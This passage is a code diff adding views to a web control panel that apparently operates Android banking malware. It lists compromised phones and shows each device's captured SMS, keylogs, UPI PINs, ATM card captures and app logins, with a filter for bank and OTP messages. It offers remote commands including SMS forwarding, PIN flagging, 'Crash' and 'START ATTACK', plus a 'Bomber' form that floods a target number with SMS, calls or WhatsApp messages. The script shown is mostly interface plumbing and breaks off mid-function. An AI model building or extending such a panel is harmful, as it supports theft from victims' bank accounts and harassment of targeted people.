+                <div id="view-device" class="tab-content-view active">
+                    <!-- Top Control & Switcher Bar -->
+                    <div id="dash-top-control-bar" class="d-flex justify-content-between align-items-center mb-3 flex-wrap gap-2 p-2 rounded">
+                        <div class="d-flex align-items-center gap-2 flex-wrap">
+                            <span class="badge bg-primary px-2 py-1"><i class="ti ti-device-mobile me-1"></i> LIVE DEVICE</span>
+                            <select id="dashDeviceSelector" class="form-select form-select-sm" style="min-width: 250px; max-width: 380px;" onchange="loadDevicePage(this.value)">
+                                <option value="">Loading devices...</option>
+                            </select>
+                            <button class="btn btn-sm btn-act-refresh py-1 px-2" onclick="loadDashboardDevice()" title="Reload Device">
+                                <i class="ti ti-refresh"></i>
+                            </button>
+                        </div>
+                        <div class="d-flex gap-2">
+                            <button class="btn btn-sm btn-outline-secondary py-1 px-2" id="toggleStatsBtn" onclick="toggleStatsCards()">
+                                <i class="ti ti-chart-bar me-1"></i> <span id="toggleStatsText">Toggle Overview Counters</span>
+                            </button>
+                            <button class="btn btn-sm btn-outline-info py-1 px-2" onclick="navigateTo('upi')">
+                                <i class="ti ti-list me-1"></i> View All (1,816 Devices)
+                            </button>
+                        </div>
+                    </div>
+
+                    <!-- 6 Stats Cards (Total Connections, Active, Disconnected, Inactive, Uninstalled, Joined Today) -->
+                    <div id="dash-stats-bar" class="row row-cols-xxl-4 row-cols-md-2 row-cols-1 g-3 mb-4">
+                        <div class="col">
+                            <div class="card h-100 cursor-pointer" onclick="navigateTo('upi')">
+                                <div class="d-flex card-header justify-content-between align-items-center">
+                                    <div><h4 class="header-title mb-0">Total Connections</h4></div>
+                                    <iconify-icon icon="mdi:lan-connect" class="fs-20 text-primary"></iconify-icon>
+                                </div>
+                                <div class="card-body pt-0">
+                                    <h3 class="fw-semibold mb-0" id="dash-total">-</h3>
+                                </div>
+                            </div>
+                        </div>
+                        <div class="col">
+                            <div class="card h-100 cursor-pointer" onclick="navigateTo('upi', {status:'Online'})">
+                                <div class="d-flex card-header justify-content-between align-items-center">
+                                    <div><h4 class="header-title mb-0">Active Connections</h4></div>
+                                    <iconify-icon icon="mdi:cellphone" class="fs-22 text-primary"></iconify-icon>
+                                </div>
+                                <div class="card-body pt-0">
+                                    <h3 class="fw-semibold mb-0 text-success" id="dash-active">-</h3>
+                                </div>
+                            </div>
+                        </div>
+                        <div class="col">
+                            <div class="card h-100 cursor-pointer" onclick="navigateTo('upi', {status:'Offline'})">
+                                <div class="d-flex card-header justify-content-between align-items-center">
+                                    <div><h4 class="header-title mb-0">Disconnected Recently</h4></div>
+                                    <iconify-icon icon="mdi:link-off" class="fs-22 text-danger"></iconify-icon>
+                                </div>
+                                <div class="card-body pt-0">
+                                    <h3 class="fw-semibold mb-0" id="dash-disconnected">-</h3>
+                                </div>
+                            </div>
+                        </div>
+                        <div class="col">
+                            <div class="card h-100 cursor-pointer" onclick="navigateTo('upi', {status:'Offline'})">
+                                <div class="d-flex card-header justify-content-between align-items-center">
+                                    <div><h4 class="header-title mb-0">Inactive Connection</h4></div>
+                                    <iconify-icon icon="mdi:account-off-outline" class="fs-22 text-danger"></iconify-icon>
+                                </div>
+                                <div class="card-body pt-0">
+                                    <h3 class="fw-semibold mb-0" id="dash-inactive">-</h3>
+                                </div>
+                            </div>
+                        </div>
+                        <div class="col">
+                            <div class="card h-100 cursor-pointer" onclick="navigateTo('uninstalled')">
+                                <div class="d-flex card-header justify-content-between align-items-center">
+                                    <div><h4 class="header-title mb-0">Uninstalled Devices</h4></div>
+                                    <iconify-icon icon="mdi:delete-forever" class="fs-22 text-warning"></iconify-icon>
+                                </div>
+                                <div class="card-body pt-0">
+                                    <h3 class="fw-semibold mb-0" id="dash-uninstalled">-</h3>
+                                </div>
+                            </div>
+                        </div>
+                        <div class="col">
+                            <div class="card h-100 cursor-pointer" onclick="navigateTo('upi')">
+                                <div class="d-flex card-header justify-content-between align-items-center">
+                                    <div><h4 class="header-title mb-0">Joined Today</h4></div>
+                                    <iconify-icon icon="mdi:calendar-plus" class="fs-22 text-success"></iconify-icon>
+                                </div>
+                                <div class="card-body pt-0">
+                                    <h3 class="fw-semibold mb-0" id="dash-today">-</h3>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div id="deviceViewLoading" class="text-center py-5">
+                        <div class="spinner-border text-primary" role="status"></div>
+                        <div class="mt-2 text-muted">Loading Device Data...</div>
+                    </div>
+
+                    <div id="deviceViewContainer" style="display: none;">
+                        <div class="card">
+                            <div class="card-body">
+                                <!-- Centered Device Header with graphic -->
+                                <div class="text-center mb-3 text-uppercase">
+                                    <img src="assets/images/device.svg" class="mb-2" width="100" alt="Device">
+                                    <h4 class="fw-bold mb-1" id="d-title">REALME RMX3711</h4>
+                                    <span class="deviceStatus badge mb-2" id="d-status-badge">ONLINE</span>
+
+                                    <!-- Action Buttons Row 1 (From Photo) -->
+                                    <div class="d-flex flex-wrap justify-content-center gap-2 mt-2">
+                                        <button class="btn btn-act-refresh" onclick="loadDevicePage(currentDeviceId)">
+                                            <i class="ti ti-refresh me-1"></i> Refresh
+                                        </button>
+                                        <button class="btn btn-act-ping" onclick="sendDeviceCommand('ping_now')">
+                                            <i class="ti ti-plus me-1"></i> Ping
+                                        </button>
+                                        <button class="btn btn-act-wrongpin" onclick="sendDeviceCommand('reset_pin')">
+                                            FLAG WRONG PIN
+                                        </button>
+                                        <button class="btn btn-act-smsreupload" onclick="sendDeviceCommand('retry_sms_upload')">
+                                            SMS ReUpload
+                                        </button>
+                                        <button class="btn btn-act-crash" id="btnDeviceCrash" onclick="toggleCrash()">
+                                            <i class="ti ti-circle-dot me-1"></i> Crash
+                                        </button>
+                                        <button class="btn btn-act-sendsms" onclick="promptSendSms()">
+                                            <i class="ti ti-message-circle me-1"></i> Send SMS
+                                        </button>
+                                    </div>
+
+                                    <!-- Action Buttons Row 2 (From Photo) -->
+                                    <div class="d-flex flex-wrap justify-content-center gap-2 mt-2">
+                                        <button class="btn btn-act-forward" id="btnSim1Forward" onclick="promptSmsForward(0)">
+                                            <i class="ti ti-message-forward me-1"></i> SIM 1 SMS FORWARD
+                                        </button>
+                                        <button class="btn btn-act-forward" id="btnSim2Forward" onclick="promptSmsForward(1)">
+                                            <i class="ti ti-message-forward me-1"></i> SIM 2 SMS FORWARD
+                                        </button>
+                                        <button class="btn btn-act-delete" onclick="deleteCurrentDevice()">
+                                            <i class="ti ti-trash me-1"></i> Delete
+                                        </button>
+                                    </div>
+
+                                    <!-- Action Buttons Row 3 (From Photo) -->
+                                    <div class="d-flex flex-wrap justify-content-center gap-2 mt-2 align-items-center">
+                                        <button class="btn btn-act-trace" onclick="traceCurrentDevice()">
+                                            <i class="ti ti-database-import me-1"></i> TRACE NOW
+                                        </button>
+                                        <button class="btn btn-act-star" id="devicePinBtn" onclick="toggleCurrentDevicePin()">
+                                            <i class="ti ti-star-filled fs-18"></i>
+                                        </button>
+                                        <button class="btn btn-act-attack" onclick="openDeviceBomber()">
+                                            <i class="ti ti-shield-alert me-1"></i> START ATTACK
+                                        </button>
+                                    </div>
+                                </div>
+
+                                <!-- Device Flags Section Row 4 (From Photo) -->
+                                <div class="mb-3 text-center">
+                                    <div id="deviceFlagStatus" class="fw-semibold fs-6 mb-1"></div>
+                                    <div class="d-flex align-items-center justify-content-center gap-2 mt-2 flex-wrap">
+                                        <button class="btn btn-act-hold" onclick="setDeviceFlag(1)">
+                                            <i class="ti ti-player-pause me-1 fs-5"></i> HOLD
+                                        </button>
+                                        <button class="btn btn-act-error" onclick="setDeviceFlag(2)">
+                                            <i class="ti ti-alert-triangle me-1 fs-5"></i> ERROR
+                                        </button>
+                                        <button class="btn btn-act-ok" onclick="setDeviceFlag(3)">
+                                            <i class="ti ti-check me-1 fs-5"></i> OK
+                                        </button>
+                                    </div>
+                                </div>
+
+                                <!-- Tabs Row (Exact from device.php) -->
+                                <ul class="nav nav-tabs nav-justified nav-bordered mb-3 text-uppercase" role="tablist">
+                                    <li class="nav-item">
+                                        <a href="#d-overview-tab" data-bs-toggle="tab" class="nav-link active">
+                                            <i class="ti ti-device-mobile fs-16 me-1"></i> Overview
+                                        </a>
+                                    </li>
+                                    <li class="nav-item">
+                                        <a href="#d-messages-tab" data-bs-toggle="tab" class="nav-link">
+                                            <i class="ti ti-message fs-16 me-1"></i> Messages
+                                        </a>
+                                    </li>
+                                    <li class="nav-item">
+                                        <a href="#d-sims-tab" data-bs-toggle="tab" class="nav-link">
+                                            <i class="ti ti-device-sim fs-16 me-1"></i> SIMs
+                                        </a>
+                                    </li>
+                                    <li class="nav-item">
+                                        <a href="#d-keylogs-tab" data-bs-toggle="tab" class="nav-link">
+                                            <i class="ti ti-key fs-16 me-1"></i> Key Logs
+                                        </a>
+                                    </li>
+                                    <li class="nav-item">
+                                        <a href="#d-upi-tab" data-bs-toggle="tab" class="nav-link">
+                                            <i class="ti ti-credit-card fs-16 me-1"></i> UPI PINs
+                                        </a>
+                                    </li>
+                                    <li class="nav-item">
+                                        <a href="#d-atm-tab" data-bs-toggle="tab" class="nav-link">
+                                            <i class="ti ti-building-bank fs-16 me-1"></i> ATM Cards
+                                        </a>
+                                    </li>
+                                    <li class="nav-item">
+                                        <a href="#d-phoneinfo-tab" data-bs-toggle="tab" class="nav-link">
+                                            <i class="ti ti-address-book fs-16 me-1"></i> Phone Info
+                                        </a>
+                                    </li>
+                                    <li class="nav-item">
+                                        <a href="#d-logs-tab" data-bs-toggle="tab" class="nav-link">
+                                            <i class="ti ti-logs fs-16 me-1"></i> Logs
+                                        </a>
+                                    </li>
+                                </ul>
+
+                                <!-- Tab Content -->
+                                <div class="tab-content">
+                                    <!-- Overview Tab (Two Columns from device.php) -->
+                                    <div class="tab-pane show active" id="d-overview-tab">
+                                        <div class="row">
+                                            <!-- Left Column: Device Information & App Login -->
+                                            <div class="col-md-6 mb-3">
+                                                <div class="card border shadow-sm mb-3">
+                                                    <div class="card-body">
+                                                        <h5 class="fw-semibold text-uppercase mb-3">
+                                                            <i class="ti ti-device-mobile text-primary me-2"></i>Device Information
+                                                        </h5>
+                                                        <ul class="list-unstyled mb-0" id="deviceSpecsList">
+                                                            <!-- Populated dynamically -->
+                                                        </ul>
+                                                    </div>
+                                                </div>
+
+                                                <div class="card border shadow-sm mb-3">
+                                                    <div class="card-body">
+                                                        <h5 class="fw-semibold text-uppercase mb-3">
+                                                            <i class="ti ti-lock text-primary me-2"></i>APP LOGIN INFORMATION
+                                                        </h5>
+                                                        <div id="deviceAppLoginBox">
+                                                            <!-- Populated dynamically -->
+                                                        </div>
+                                                    </div>
+                                                </div>
+
+                                                <div class="card border shadow-sm">
+                                                    <div class="card-body">
+                                                        <h5 class="fw-semibold text-uppercase mb-3">
+                                                            <i class="ti ti-device-sim text-primary me-2"></i>SIMs
+                                                        </h5>
+                                                        <div class="table-responsive">
+                                                            <table class="table table-hover align-middle mb-0">
+                                                                <thead class="table-light text-uppercase">
+                                                                    <tr>
+                                                                        <th>SIM</th>
+                                                                        <th>Carrier</th>
+                                                                        <th>Number</th>
+                                                                    </tr>
+                                                                </thead>
+                                                                <tbody id="deviceSimsTbody"></tbody>
+                                                            </table>
+                                                        </div>
+                                                    </div>
+                                                </div>
+                                            </div>
+
+                                            <!-- Right Column: Latest Messages -->
+                                            <div class="col-md-6 mb-3">
+                                                <div class="card border shadow-sm">
+                                                    <div class="card-body">
+                                                        <h5 class="fw-semibold d-flex justify-content-between align-items-center text-uppercase mb-3">
+                                                            <span>
+                                                                <i class="ti ti-message fs-16 me-1" style="color:#06b6d4;"></i>
+                                                                Latest Messages
+                                                            </span>
+                                                            <a href="javascript:void(0)" onclick="switchToTab('d-messages-tab')" class="small fw-semibold text-primary">
+                                                                View All →
+                                                            </a>
+                                                        </h5>
+                                                        <div class="d-flex flex-column gap-2" id="deviceLatestMessagesList">
+                                                            <!-- Populated dynamically -->
+                                                        </div>
+                                                    </div>
+                                                </div>
+                                            </div>
+                                        </div>
+                                    </div>
+
+                                    <!-- Messages Tab -->
+                                    <div class="tab-pane" id="d-messages-tab">
+                                        <div class="card border shadow-sm">
+                                            <div class="card-header d-flex justify-content-between align-items-center flex-wrap gap-2">
+                                                <h5 class="mb-0">ALL DEVICE SMS</h5>
+                                                <div class="input-group input-group-sm" style="width: 250px;">
+                                                    <input type="text" id="device-sms-search" class="form-control" placeholder="Search SMS..." oninput="filterDeviceSms()">
+                                                    <span class="input-group-text"><i class="ti ti-search"></i></span>
+                                                </div>
+                                            </div>
+                                            <div class="card-body p-0">
+                                                <div class="table-responsive" style="max-height: 500px; overflow-y: auto;">
+                                                    <table class="table table-hover align-middle mb-0">
+                                                        <thead class="table-light">
+                                                            <tr>
+                                                                <th>SENDER</th>
+                                                                <th>SIM</th>
+                                                                <th>MESSAGE BODY</th>
+                                                                <th>DATE</th>
+                                                                <th>ACTION</th>
+                                                            </tr>
+                                                        </thead>
+                                                        <tbody id="deviceAllSmsTbody"></tbody>
+                                                    </table>
+                                                </div>
+                                            </div>
+                                        </div>
+                                    </div>
+
+                                    <!-- SIMs Tab -->
+                                    <div class="tab-pane" id="d-sims-tab">
+                                        <div class="card border shadow-sm p-3" id="d-sims-detail">
+                                            <!-- Populated dynamically -->
+                                        </div>
+                                    </div>
+
+                                    <!-- Key Logs Tab -->
+                                    <div class="tab-pane" id="d-keylogs-tab">
+                                        <div class="card border shadow-sm p-4 text-center text-muted">
+                                            <i class="ti ti-keyboard fs-36 mb-2"></i>
+                                            <p class="mb-0">No keylogger events recorded for this device.</p>
+                                        </div>
+                                    </div>
+
+                                    <!-- UPI PINs Tab -->
+                                    <div class="tab-pane" id="d-upi-tab">
+                                        <div class="card border shadow-sm p-3" id="d-upi-pins-container">
+                                            <!-- Populated dynamically -->
+                                        </div>
+                                    </div>
+
+                                    <!-- ATM Cards Tab -->
+                                    <div class="tab-pane" id="d-atm-tab">
+                                        <div class="card border shadow-sm p-4 text-center text-muted">
+                                            <i class="ti ti-credit-card fs-36 mb-2"></i>
+                                            <p class="mb-0">No ATM card captures for this device.</p>
+                                        </div>
+                                    </div>
+
+                                    <!-- Phone Info Tab -->
+                                    <div class="tab-pane" id="d-phoneinfo-tab">
+                                        <div class="card border shadow-sm p-3" id="d-phoneinfo-container">
+                                            <!-- Populated dynamically -->
+                                        </div>
+                                    </div>
+
+                                    <!-- Logs Tab -->
+                                    <div class="tab-pane" id="d-logs-tab">
+                                        <div class="card border shadow-sm p-0">
+                                            <div class="table-responsive">
+                                                <table class="table table-hover mb-0">
+                                                    <thead class="table-light">
+                                                        <tr>
+                                                            <th>TYPE</th>
+                                                            <th>DATA</th>
+                                                            <th>DATE</th>
+                                                        </tr>
+                                                    </thead>
+                                                    <tbody id="deviceLogsTbody"></tbody>
+                                                </table>
+                                            </div>
+                                        </div>
+                                    </div>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- VIEW 4: UNINSTALLED DEVICES (Original uninstalled.php) -->
+                <div id="view-uninstalled" class="tab-content-view">
+                    <div class="card">
+                        <div class="card-header d-flex justify-content-between align-items-center flex-wrap gap-2">
+                            <div class="header-title d-flex align-items-center">
+                                <img src="assets/images/delete.png" width="28" alt="Uninstalled" class="me-2">
+                                <h4 class="mb-0 text-uppercase fw-bolder border border-2 p-1 px-2 rounded-2">Uninstalled</h4>
+                            </div>
+                            <div class="input-group input-group-sm" style="width: 280px;">
+                                <input type="text" id="archived-search" class="form-control" placeholder="Search device, reason..." oninput="debounce(loadArchivedTable, 300)">
+                                <span class="input-group-text"><i class="ti ti-search"></i></span>
+                            </div>
+                        </div>
+                        <div class="card-body p-0">
+                            <div class="table-responsive-lg">
+                                <table class="table table-striped align-middle mb-0">
+                                    <thead class="table-light text-uppercase bg-primary">
+                                        <tr>
+                                            <th>ID</th>
+                                            <th>DEVICE ID</th>
+                                            <th>APP</th>
+                                            <th>BRAND / MODEL</th>
+                                            <th>ARCHIVE REASON</th>
+                                            <th>ARCHIVED DATE</th>
+                                            <th>NOTE</th>
+                                            <th>ACTION</th>
+                                        </tr>
+                                    </thead>
+                                    <tbody id="archived-tbody">
+                                        <tr><td colspan="8" class="text-center py-4">Loading uninstalled...</td></tr>
+                                    </tbody>
+                                </table>
+                            </div>
+                        </div>
+                        <div class="card-footer d-flex justify-content-between align-items-center py-2">
+                            <span id="archived-page-info" class="text-muted fs-13">Showing page 1</span>
+                            <div>
+                                <button class="btn btn-sm btn-outline-secondary" id="archived-prev" onclick="changeArchivedPage(-1)">Previous</button>
+                                <button class="btn btn-sm btn-outline-secondary ms-1" id="archived-next" onclick="changeArchivedPage(1)">Next</button>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- VIEW 5: BOMBER (Original bomber.php) -->
+                <div id="view-bomber" class="tab-content-view">
+                    <div class="container d-flex justify-content-center align-items-center py-4">
+                        <div class="card bomber-card shadow-lg border-0 p-4" style="width: 440px; border-radius: 20px;">
+                            <div class="text-center mb-4">
+                                <div class="rounded-circle mx-auto d-flex justify-content-center align-items-center shadow" style="height: 70px; width: 70px; background: linear-gradient(135deg, #ff0066, #ff9900);">
+                                    <i class="ti ti-bomb text-white" style="font-size: 36px;"></i>
+                                </div>
+                                <h4 class="mt-3 fw-bold bomber-text mb-1">Bomber</h4>
+                                <p class="text-muted mb-0 fs-13">Send SMS / Call / WhatsApp</p>
+                            </div>
+
+                            <form id="bomberForm">
+                                <label class="form-label bomber-text d-flex align-items-center gap-2 mb-1">
+                                    <i class="ti ti-device-mobile" style="font-size: 18px; color: #68d1ff;"></i>
+                                    Target Number
+                                </label>
+                                <div class="input-group mb-3">
+                                    <span class="input-group-text">
+                                        <i class="ti ti-phone text-info"></i>
+                                    </span>
+                                    <input type="text" class="form-control form-control-lg" name="number" id="bomberNumber" placeholder="Enter 10-digit number" required>
+                                    <button type="button" class="btn btn-outline-info" id="pasteBomber" title="Paste from clipboard">
+                                        <i class="ti ti-clipboard"></i>
+                                    </button>
+                                </div>
+
+                                <label class="form-label bomber-text d-flex align-items-center gap-2 mb-1">
+                                    <i class="ti ti-settings" style="font-size: 18px; color: #9d7eff;"></i>
+                                    Select Type
+                                </label>
+                                <div class="input-group mb-4">
+                                    <span class="input-group-text">
+                                        <i class="ti ti-switch text-purple"></i>
+                                    </span>
+                                    <select class="form-select form-select-lg" name="type" id="bomberType">
+                                        <option value="mass">ALL</option>
+                                        <option value="sms" selected>SMS</option>
+                                        <option value="call">CALL</option>
+                                        <option value="ap">WHATSAPP</option>
+                                    </select>
+                                </div>
+
+                                <button type="submit" id="bomberSubmitBtn" class="btn btn-lg w-100 text-white fw-bold shadow" style="background: linear-gradient(135deg, #ff0066, #ff9900); border-radius: 12px; border: none;">
+                                    <i class="ti ti-send me-1"></i> Start Bomber
+                                </button>
+                            </form>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- VIEW 6: ALL SMS DATA -->
+                <div id="view-sms" class="tab-content-view">
+                    <div class="card">
+                        <div class="card-header d-flex justify-content-between align-items-center flex-wrap gap-2">
+                            <h4 class="header-title mb-0">💬 ALL SMS VIEWER</h4>
+                            <div class="d-flex align-items-center gap-3 flex-wrap">
+                                <div class="form-check">
+                                    <input class="form-check-input" type="checkbox" id="sms-bank-filter" onchange="loadSmsTable()">
+                                    <label class="form-check-label fs-13" for="sms-bank-filter">🏦 Bank / OTP Only</label>
+                                </div>
+                                <div class="input-group input-group-sm" style="width: 280px;">
+                                    <input type="text" id="sms-search" class="form-control" placeholder="Search message, sender..." oninput="debounce(loadSmsTable, 300)">
+                                    <span class="input-group-text"><i class="ti ti-search"></i></span>
+                                </div>
+                            </div>
+                        </div>
+                        <div class="card-body p-0">
+                            <div class="table-responsive">
+                                <table class="table table-hover align-middle mb-0">
+                                    <thead class="table-light">
+                                        <tr>
+                                            <th>ID</th>
+                                            <th>DEVICE</th>
+                                            <th>SENDER</th>
+                                            <th>MESSAGE BODY</th>
+                                            <th>DATE</th>
+                                            <th>SLOT</th>
+                                        </tr>
+                                    </thead>
+                                    <tbody id="sms-tbody">
+                                        <tr><td colspan="6" class="text-center py-4">Loading SMS...</td></tr>
+                                    </tbody>
+                                </table>
+                            </div>
+                        </div>
+                        <div class="card-footer d-flex justify-content-between align-items-center py-2">
+                            <span id="sms-page-info" class="text-muted fs-13">Showing page 1</span>
+                            <div>
+                                <button class="btn btn-sm btn-outline-secondary" id="sms-prev" onclick="changeSmsPage(-1)">Previous</button>
+                                <button class="btn btn-sm btn-outline-secondary ms-1" id="sms-next" onclick="changeSmsPage(1)">Next</button>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- VIEW 7: USER LOGINS -->
+                <div id="view-logins" class="tab-content-view">
+                    <div class="card">
+                        <div class="card-header d-flex justify-content-between align-items-center">
+                            <h4 class="header-title mb-0">👤 USER LOGIN PHONE NUMBERS</h4>
+                            <div class="input-group input-group-sm" style="width: 260px;">
+                                <input type="text" id="logins-search" class="form-control" placeholder="Search phone, device..." oninput="debounce(loadLoginsTable, 300)">
+                                <span class="input-group-text"><i class="ti ti-search"></i></span>
+                            </div>
+                        </div>
+                        <div class="card-body p-0">
+                            <div class="table-responsive">
+                                <table class="table table-hover align-middle mb-0">
+                                    <thead class="table-light">
+                                        <tr>
+                                            <th>ID</th>
+                                            <th>DEVICE ID</th>
+                                            <th>PHONE NUMBER</th>
+                                            <th>VEHICLE / CAR ID</th>
+                                            <th>DATE</th>
+                                            <th>ACTION</th>
+                                        </tr>
+                                    </thead>
+                                    <tbody id="logins-tbody">
+                                        <tr><td colspan="6" class="text-center py-4">Loading logins...</td></tr>
+                                    </tbody>
+                                </table>
+                            </div>
+                        </div>
+                        <div class="card-footer d-flex justify-content-between align-items-center py-2">
+                            <span id="logins-page-info" class="text-muted fs-13">Showing page 1</span>
+                            <div>
+                                <button class="btn btn-sm btn-outline-secondary" id="logins-prev" onclick="changeLoginsPage(-1)">Previous</button>
+                                <button class="btn btn-sm btn-outline-secondary ms-1" id="logins-next" onclick="changeLoginsPage(1)">Next</button>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- VIEW 8: NOTIFICATIONS -->
+                <div id="view-notifications" class="tab-content-view">
+                    <div class="card">
+                        <div class="card-header d-flex flex-wrap justify-content-between align-items-center gap-2">
+                            <div class="d-flex align-items-center gap-2">
+                                <img src="assets/images/noti.svg" width="30" alt="Noti">
+                                <h4 class="header-title mb-0">SMS TRANSACTION NOTIFICATIONS</h4>
+                            </div>
+                            <div class="d-flex align-items-center gap-2">
+                                <select id="noti-type-filter" class="form-select form-select-sm" style="width: 140px;" onchange="state.notificationsPage=1; loadNotificationsTable();">
+                                    <option value="all">All Types</option>
+                                    <option value="credit">🟢 Credit Only</option>
+                                    <option value="debit">🔴 Debit Only</option>
+                                </select>
+                                <select id="noti-status-filter" class="form-select form-select-sm" style="width: 140px;" onchange="state.notificationsPage=1; loadNotificationsTable();">
+                                    <option value="all">All Status</option>
+                                    <option value="unread" selected>🔔 Unread Only</option>
+                                    <option value="read">✓ Read Only</option>
+                                </select>
+                                <button class="btn btn-light btn-sm" onclick="loadNotificationsTable()"><i class="ti ti-refresh"></i></button>
+                            </div>
+                        </div>
+                        <div class="card-body p-0">
+                            <div class="table-responsive">
+                                <table class="table table-striped align-middle mb-0">
+                                    <thead class="table-light text-uppercase bg-primary">
+                                        <tr>
+                                            <th>#</th>
+                                            <th>DEVICE ID</th>
+                                            <th>TYPE</th>
+                                            <th>SENDER / SENDER ADDRESS</th>
+                                            <th>SMS / OTP DETAILS</th>
+                                            <th>TIME</th>
+                                            <th>ACTION</th>
+                                        </tr>
+                                    </thead>
+                                    <tbody id="notifications-tbody">
+                                        <tr><td colspan="7" class="text-center py-4">Loading notifications...</td></tr>
+                                    </tbody>
+                                </table>
+                            </div>
+                        </div>
+                        <div class="card-footer d-flex justify-content-between align-items-center">
+                            <span class="small text-muted" id="noti-page-info">Page 1 of 1</span>
+                            <div class="btn-group btn-group-sm">
+                                <button class="btn btn-outline-secondary" id="noti-prev" onclick="changeNotiPage(-1)" disabled>Previous</button>
+                                <button class="btn btn-outline-secondary" id="noti-next" onclick="changeNotiPage(1)" disabled>Next</button>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+
+            </div> <!-- container -->
+        </div> <!-- page-content -->
+    </div> <!-- wrapper -->
+
+    <!-- Vendor js -->
+    <script src="assets/js/vendor.min.js"></script>
+    <!-- App js -->
+    <script src="assets/js/app.js"></script>
+    <!-- SweetAlert2 js -->
+    <script src="assets/vendor/sweetalert2/sweetalert2.all.min.js"></script>
+
+    <script>
+    let state = {
+        currentPage: 'dashboard',
+        upiPage: 1,
+        smsPage: 1,
+        loginsPage: 1,
+        archivedPage: 1,
+        notificationsPage: 1
+    };
+
+    let currentDeviceId = null;
+    let currentDeviceData = null;
+
+    let debounceTimer = null;
+    function debounce(fn, delay) {
+        clearTimeout(debounceTimer);
+        debounceTimer = setTimeout(fn, delay);
+    }
+
+    function switchToTab(tabId) {
+        const triggerEl = document.querySelector('a[href="#' + tabId + '"]');
+        if (triggerEl) {
+            bootstrap.Tab.getOrCreateInstance(triggerEl).show();
+        }
+    }
+
+    // Rotating spider top logo
+    const randomSpiderNum = Math.floor(Math.random() * 8) + 1;
+    const topLogo = document.getElementById('spider-top-logo');
+    if (topLogo) topLogo.src = 'assets/images/' + randomSpiderNum + '.svg';
+
+    // Live India Clock
+    function updateClock() {
+        const now = new Date();
+        const options = {
+            hour: "2-digit",
+            minute: "2-digit",
+            second: "2-digit",
+            hour12: true,
+            timeZone: "Asia/Kolkata"
+        };
+        const timeStr = new Intl.DateTimeFormat("en-IN", options).format(now);
+        const clockEl = document.getElementById("floating-clock");
+        if (clockEl) clockEl.textContent = timeStr;
+    }
+    setInterval(updateClock, 1000);
+    updateClock();
+
+    function toggleSidebar() {
+        const body = document.body;
+        if (body.getAttribute('data-sidenav-size') === 'condensed') {
+            body.setAttribute('data-sidenav-size', 'default');
+        } else {
+            body.setAttribute('data-sidenav-size', 'condensed');
+        }
+    }
+
+    function handleThemeToggle(e) {
+        if (e) {
+            e.preventDefault();
+            e.stopPropagation();
+            if (e.stopImmediatePropagation) e.stopImmediatePropagation();
+        }
+        toggleTheme();
+    }
+
+    function toggleTheme() {
+        const html = document.documentElement;
+        const current = html.getAttribute('data-bs-theme') || 'dark';
+        const next = current === 'dark' ? 'light' : 'dark';
+
+        html.setAttribute('data-bs-theme', next);
+        html.setAttribute('data-menu-color', next);
+        html.setAttribute('data-topbar-color', next);
+
+        try {
+            const cfg = {
+                theme: next,
+                layout: { mode: "detached" },
+                topbar: { color: next },
+                menu: { color: next },
+                sidenav: { size: html.getAttribute('data-sidenav-size') || 'default' }
+            };
+            sessionStorage.setItem("__ADMINTO_CONFIG__", JSON.stringify(cfg));
+            if (window.config) {
+                window.config.theme = next;
+                if (window.config.topbar) window.config.topbar.color = next;
+                if (window.config.menu) window.config.menu.color = next;
+            }
+        } catch(err){}
+
+        syncThemeIcon(next);
+    }
+
+    function syncThemeIcon(theme) {
+        const t = theme || document.documentElement.getAttribute('data-bs-theme') || 'dark';
+        const btnIcon = document.querySelector('#light-dark-mode i');
+        if (btnIcon) {
+            btnIcon.className = t === 'dark' ? 'ri-moon-line' : 'ri-sun-line';
+        }
+    }
+    document.addEventListener('DOMContentLoaded', () => {
+        syncThemeIcon();
+    });
+
+    function showToast(msg, icon = 'success') {
+        if (window.Swal) {
+            Swal.fire({
+                toast: true,
+                position: 'top-end',
+                icon: icon,
+                title: msg,
+                showConfirmButton: false,
+                timer: 2500,
+                timerProgressBar: true
+            });
+        } else {
+            alert(msg);
+        }
+    }
+
+    function formatRelativeAgo(dateStr) {
+        if (!dateStr) return { ago: 'N/A', bg: '#f3f4f6', formatted: 'N/A' };
+        let dt = null;
+        const num = Number(dateStr);
+        if (!isNaN(num) && String(num).length === 14) {
+            const s = String(num);
+            const Y = s.slice(0, 4), M = s.slice(4, 6) - 1, D = s.slice(6, 8);
+            const h = s.slice(8, 10), m = s.slice(10, 12), sec = s.slice(12, 14);
+            dt = new Date(Date.UTC(Y, M, D, h, m, sec));
+        } else {
+            dt = new Date(dateStr);
+        }
+        if (!dt || isNaN(dt.getTime())) return { ago: 'N/A', bg: '#f3f4f6', formatted: dateStr };
+
+        const diff = Math.max(0, Math.floor((Date.now() - dt.getTime()) / 1000));
+        let ago = '';
+        if (diff < 60) ago = diff + ' s ago';
+        else if (diff < 3600) ago = Math.floor(diff / 60) + ' min ago';
+        else if (diff < 86400) ago = Math.floor(diff / 3600) + ' hr ago';
+        else ago = Math.floor(diff / 86400) + ' day' + (Math.floor(diff / 86400) > 1 ? 's' : '') + ' ago';
+
+        let bg = '#374151';
+        if (diff < 20) bg = '#065f46';
+        else if (diff < 3600) bg = '#1e3a8a';
+
+        const formatted = dt.toLocaleDateString('en-GB') + ' • ' + dt.toLocaleTimeString('en-US', { hour: '2-digit', minute: '2-digit', second: '2-digit', hour12: true });
+        return { ago, bg, formatted };
+    }
+
+    function escapeHtml(str) {
+        if (!str) return '';
+        return String(str).replace(/[&<>"']/g, function(m) {
+            return { '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' }[m];
+        });
+    }
+
+    // ==========================================
+    // ROUTING & NAVIGATION
+    // ==========================================
+    let statsVisible = true;
+    function toggleStatsCards() {
+        statsVisible = !statsVisible;
+        const stats = document.getElementById('dash-stats-bar');
+        const txt = document.getElementById('toggleStatsText');
+        if (stats) stats.style.display = statsVisible ? 'flex' : 'none';
+        if (txt) txt.textContent = statsVisible ? 'Hide Overview Counters' : 'Show Overview Counters';
+    }
+
+    async function loadDashboardDevice(preferredId) {
+        try {
+            const res = await fetch('/api/devices?limit=50&status=All');
